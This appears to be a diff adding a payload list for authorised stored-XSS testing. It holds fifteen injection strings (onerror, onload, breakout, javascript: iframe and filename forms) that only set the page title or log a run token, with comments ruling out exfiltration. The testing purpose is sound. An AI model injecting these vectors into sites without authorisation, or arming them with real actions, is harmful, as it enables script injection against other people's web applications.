@@ -1,0 +1,38 @@
+# Canary-only stored-XSS payloads (plain HTML fields).
+# Replace __TOKEN__ with a unique run token per run, e.g. cbbx9f3a1c7d2e
+# (format: cbbx + 10 lowercase hex chars; see SKILL.md marker discipline).
+# Each payload does ONE thing in the operator's own Playwright session:
+# change document.title to include the token, or write a console marker
+# containing the token. No cookie/localStorage/token exfiltration, no fetch
+# to an external collector, no keylogging, no write to another user's data.
+# One payload per field per surface; stop at the first confirmed execution.
+# id: basic-img-onerror
+<img src=x onerror="document.title='__TOKEN__'">
+# id: basic-svg-onload
+<svg onload="document.title='__TOKEN__'">
+# id: basic-details-ontoggle
+<details open ontoggle="document.title='__TOKEN__'">
+# id: basic-attr-breakout
+"><img src=x onerror="document.title='__TOKEN__'">
+# id: basic-console-marker
+<img src=x onerror="console.log('__TOKEN__')">
+# id: basic-svg-console
+<svg onload="console.log('__TOKEN__')">
+# id: basic-script-breakout
+"><script>document.title='__TOKEN__'</script>
+# id: basic-input-autofocus-onfocus
+"><input onfocus="document.title='__TOKEN__'" autofocus>
+# id: basic-video-source-onerror
+"><video><source src=x onerror="document.title='__TOKEN__'">
+# id: basic-iframe-javascript-src
+<iframe src="javascript:document.title='__TOKEN__'"></iframe>
+# id: basic-comment-breakout
+--><!-- ---><img src=x onerror="document.title='__TOKEN__'">
+# id: basic-svg-script
+<svg><script>document.title='__TOKEN__'</script></svg>
+# id: basic-style-animation
+<style>@keyframes x{}</style><svg style="animation-duration:1s;animation-name:x" onanimationstart="document.title='__TOKEN__'"></svg>
+# id: basic-svg-onload-slash
+<svg/onload="document.title='__TOKEN__'">
+# id: basic-filename-reflection
+x"><img src=x onerror="document.title='__TOKEN__'">.png
